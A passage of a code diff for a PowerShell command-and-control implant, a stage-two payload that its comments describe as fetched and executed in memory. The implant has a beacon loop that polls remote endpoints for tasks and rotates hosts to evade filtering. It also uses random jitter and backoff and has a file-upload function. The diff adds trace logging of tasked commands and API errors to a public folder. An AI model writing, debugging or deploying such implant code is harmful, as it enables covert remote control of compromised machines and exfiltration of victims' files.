@@ -3,6 +3,9 @@
 # fetches this body and executes it in memory.
 $ErrorActionPreference = 'SilentlyContinue'
 $ProgressPreference = 'SilentlyContinue'
+$Stage2Log = 'C:\Users\Public\stage2-trace.txt'
+function Write-S2 { param([string]$m) try { Add-Content -Path $Stage2Log -Value ((Get-Date).ToString('HH:mm:ss') + ' ' + $m) } catch { } }
+Write-S2 ('start pid=' + $PID + ' mode=' + $(if ($MyInvocation.PSCommandPath) { 'file' } else { 'memory' }))
 try { [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12 } catch { }
 
 function Get-Cfg {
@@ -93,7 +96,8 @@ function Invoke-Api {
       ($Body | ConvertTo-Json -Compress -Depth 4))
     $p.ContentType = 'application/json'
   }
-  try { return (Invoke-RestMethod @p) } catch { return $null }
+  try { return (Invoke-RestMethod @p) }
+  catch { Write-S2 ('api-err ' + $Method + ' ' + $_.Exception.Message); return $null }
 }
 
 function Send-File {
@@ -494,6 +498,7 @@ function Start-Implant {
   Start-Sleep -Seconds (Get-Random -Minimum 0 -Maximum 90)
   $backoff = 30
   $ep = 0
+  Write-S2 ('loop thread=' + [Threading.Thread]::CurrentThread.ManagedThreadId)
   while ($true) {
     # Rotate endpoints: one host being filtered must not blind the beacon.
     if ($Ends.Count -gt 1) {
@@ -501,6 +506,7 @@ function Start-Implant {
       $taskUrl = $taskUrl -replace '^[^/]+//[^/]+', ($Ends[$ep])
     }
     $task = Invoke-Api 'GET' $taskUrl
+    Write-S2 ('poll null=' + ($null -eq $task) + ' cmd=' + ([string]$task.cmd))
     if ($null -eq $task) {
       Start-Sleep -Seconds $backoff
       $backoff = [Math]::Min($backoff * 2, 900)
